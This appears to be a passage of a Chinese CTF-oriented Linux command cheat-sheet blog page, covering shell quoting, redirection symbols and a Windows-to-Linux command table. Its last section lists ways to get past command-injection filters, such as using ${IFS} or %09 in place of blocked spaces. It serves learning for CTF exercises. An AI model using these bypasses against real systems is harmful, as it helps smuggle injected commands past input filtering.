+<p>冷知识：单引号里塞单引号用 <code>&#39;\&#39;&#39;</code>（闭+转义+开）；<code>$(...)</code> 比反引号强在能嵌套 <code>$(cat $(find ...))</code>；shell 双引号里 <code>\</code> 只在 <code>\$ \&quot; \\ 换行</code> 前有效。</p>
+<h2 id="11-符号速查"><a href="#11-符号速查" class="headerlink" title="11. 符号速查"></a>11. 符号速查</h2><table>
+<thead>
+<tr>
+<th>符号</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>&gt;</code> &#x2F; <code>&gt;&gt;</code></td>
+<td>输出重定向：覆盖写 &#x2F; 追加写</td>
+</tr>
+<tr>
+<td><code>2&gt;</code> &#x2F; <code>2&gt;/dev/null</code></td>
+<td>stderr 重定向 &#x2F; 丢弃报错</td>
+</tr>
+<tr>
+<td><code>&lt;</code></td>
+<td>输入重定向</td>
+</tr>
+<tr>
+<td><code>|</code></td>
+<td>管道</td>
+</tr>
+<tr>
+<td><code>$( )</code> &#x2F; 反引号</td>
+<td>命令替换</td>
+</tr>
+<tr>
+<td><code>*</code> <code>?</code></td>
+<td>通配符：任意多字符 &#x2F; 单字符</td>
+</tr>
+<tr>
+<td><code>~</code></td>
+<td>当前用户家目录</td>
+</tr>
+<tr>
+<td><code>&amp;&amp;</code> <code>||</code> <code>;</code></td>
+<td>逻辑串联</td>
+</tr>
+</tbody></table>
+<h2 id="12-Windows-↔-Linux-对照（肌肉记忆迁移）"><a href="#12-Windows-↔-Linux-对照（肌肉记忆迁移）" class="headerlink" title="12. Windows ↔ Linux 对照（肌肉记忆迁移）"></a>12. Windows ↔ Linux 对照（肌肉记忆迁移）</h2><table>
+<thead>
+<tr>
+<th>想干啥</th>
+<th>Windows (cmd&#x2F;PowerShell)</th>
+<th>Linux</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>列目录</td>
+<td><code>dir</code></td>
+<td><code>ls -la</code></td>
+</tr>
+<tr>
+<td>读文件</td>
+<td><code>type</code></td>
+<td><code>cat</code></td>
+</tr>
+<tr>
+<td>删文件</td>
+<td><code>del</code></td>
+<td><code>rm</code></td>
+</tr>
+<tr>
+<td>复制&#x2F;移动</td>
+<td><code>copy</code> &#x2F; <code>move</code></td>
+<td><code>cp</code> &#x2F; <code>mv</code></td>
+</tr>
+<tr>
+<td>内容搜索</td>
+<td><code>findstr</code></td>
+<td><code>grep</code></td>
+</tr>
+<tr>
+<td>找命令位置</td>
+<td><code>where</code></td>
+<td><code>which</code></td>
+</tr>
+<tr>
+<td>看IP</td>
+<td><code>ipconfig</code></td>
+<td><code>ip addr</code></td>
+</tr>
+<tr>
+<td>看进程</td>
+<td><code>tasklist</code></td>
+<td><code>ps aux</code></td>
+</tr>
+<tr>
+<td>看端口</td>
+<td><code>netstat -an</code></td>
+<td><code>netstat -tlnp</code></td>
+</tr>
+<tr>
+<td>递归删目录</td>
+<td><code>rd /s</code></td>
+<td><code>rm -rf</code></td>
+</tr>
+<tr>
+<td>ping</td>
+<td><code>ping</code>（默认4次）</td>
+<td><code>ping -c 4</code>（默认无限!）</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>PowerShell 冷知识：<code>ls</code> <code>cat</code> <code>pwd</code> <code>whoami</code> 在 PowerShell 里能敲，那是给 cmdlet 起的 Unix 风别名（ls→Get-ChildItem），不是真有这些程序；<code>grep</code> <code>find</code> <code>tac</code> 就没有了。</p>
+</blockquote>
+<h2 id="13-命令被过滤时"><a href="#13-命令被过滤时" class="headerlink" title="13. 命令被过滤时"></a>13. 命令被过滤时</h2><p>空格被禁：<code>${IFS}</code>、<code>%09</code>(Tab)、<code>&lt;&gt;</code>重定向符顶替<br>cat 被禁：见第 3 节替代全家桶<br>关键字被禁的完整绕过体系 → 翻博客《命令执行绕过技巧大全》</p>
+
+        </div>
+
+        
+            <section class="post-copyright">
+                
+                    <p class="copyright-item">
+                        <span>Author:</span>
+                        <span>John Doe</span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>Permalink:</span>
+                        <span><a href="https://cai-cai-jun.github.io/2026/11/27/Linux%E5%91%BD%E4%BB%A4%E9%80%9F%E6%9F%A5%E8%A1%A8/">https://cai-cai-jun.github.io/2026/11/27/Linux%E5%91%BD%E4%BB%A4%E9%80%9F%E6%9F%A5%E8%A1%A8/</a></span>
+                    </p>
+                
+                
+                    <p class="copyright-item">
+                        <span>License:</span>
+                        <span>Copyright (c) 2019 <a target="_blank" rel="noopener" href="http://creativecommons.org/licenses/by-nc/4.0/">CC-BY-NC-4.0</a> LICENSE</span>
+                    </p>
+                
+                
+                     <p class="copyright-item">
+                         <span>Slogan:</span>
+                         <span>Do you believe in <strong>DESTINY</strong>?</span>
+                     </p>
+                
+
+            </section>
+        
+        <section class="post-tags">
+            <div>
+                <span>Tag(s):</span>
+                <span class="tag">
+                    
+                    
+                        <a href="/tags/CTF/"># CTF</a>
+                    
+                        <a href="/tags/Linux%E5%91%BD%E4%BB%A4/"># Linux命令</a>
+                    
+                        <a href="/tags/%E9%80%9F%E6%9F%A5%E8%A1%A8/"># 速查表</a>
+                    
+                        <a href="/tags/webshell/"># webshell</a>
+                    
+                        
+                </span>
+            </div>
+            <div>
+                <a href="javascript:window.history.back();">back</a>
+                <span>· </span>
+                <a href="/">home</a>
+            </div>
+        </section>
+        <section class="post-nav">
+            
+                <a class="prev" rel="prev" href="/2026/11/29/%E5%8F%8D%E5%BC%B9Shell%E4%BB%8E%E5%8E%9F%E7%90%86%E5%88%B0%E5%85%A8%E9%93%BE%E8%B7%AF%E5%AE%9E%E6%88%98/">反弹Shell从原理到全链路实战</a>
+            
+            
+            <a class="next" rel="next" href="/2026/11/26/%E6%96%87%E4%BB%B6%E4%B8%8A%E4%BC%A0%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0/">文件上传从入门到入坟</a>
+            
+        </section>
+
+
+    </article>
+</div>
+
+            </div>
+            <footer id="footer" class="footer">
+    <div class="copyright">
+        <span>© John Doe | Powered by <a href="https://hexo.io" target="_blank">Hexo</a> & <a href="https://github.com/Siricee/hexo-theme-Chic" target="_blank">Chic</a></span>
+    </div>
+</footer>
+
+    </div>
+</body>
+
+</html>
